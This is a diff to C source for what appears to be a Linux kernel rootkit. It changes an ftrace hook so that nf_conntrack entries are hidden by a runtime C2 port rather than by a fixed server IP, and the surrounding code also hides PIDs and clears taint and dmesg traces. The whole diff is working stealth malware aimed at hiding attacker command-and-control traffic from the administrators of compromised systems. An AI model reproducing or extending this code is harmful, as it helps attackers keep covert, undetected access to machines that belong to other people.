@@ -2,6 +2,7 @@
 #include "../ftrace/ftrace_helper.h"
 #include "../include/clear_taint_dmesg.h"
 #include "../include/hidden_pids.h"
+#include "../include/dyn.h"
 
 extern char saved_ftrace_value[64];
 extern bool ftrace_write_intercepted;
@@ -15,8 +16,6 @@ extern bool ftrace_write_intercepted;
 
 static DEFINE_SPINLOCK(ftrace_read_lock);
 static unsigned long last_ftrace_read_jiffies = 0;
-
-static __be32 hidden_conntrack_ip;
 
 static const char *virtual_fs_types[] = {
     "proc", "procfs", "sysfs", "tracefs", "debugfs", NULL
@@ -540,16 +539,22 @@ static notrace bool is_nf_conntrack_file(struct file *file)
     return true;
 }
 
+/* Conntrack entries are hidden by the C2 port (runtime value), not by IP:
+ * a line looks like "... dport=8081 src=... dst=..." so matching
+ * "dport=<port>" / "sport=<port>" is enough and survives a VPS change. */
 static notrace bool line_contains_hidden_ip(const char *line)
 {
-    char ip_str[20];
-    
+    char p1[24], p2[24];
+    u16 hp;
+
     if (!line)
         return false;
-    
-    snprintf(ip_str, sizeof(ip_str), "%pI4", &hidden_conntrack_ip);
-    
-    return (strstr(line, ip_str) != NULL);
+
+    hp = dyn_port();
+    snprintf(p1, sizeof(p1), "dport=%u", hp);
+    snprintf(p2, sizeof(p2), "sport=%u", hp);
+
+    return (strstr(line, p1) != NULL) || (strstr(line, p2) != NULL);
 }
 
 static notrace ssize_t filter_conntrack_output(char __user *user_buf, ssize_t bytes_read)
@@ -1876,7 +1881,6 @@ static struct ftrace_hook hooks[] = {
 };
 
 notrace int clear_taint_dmesg_init(void) {
-    hidden_conntrack_ip = in_aton(YOUR_SRV_IP);
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 }
 
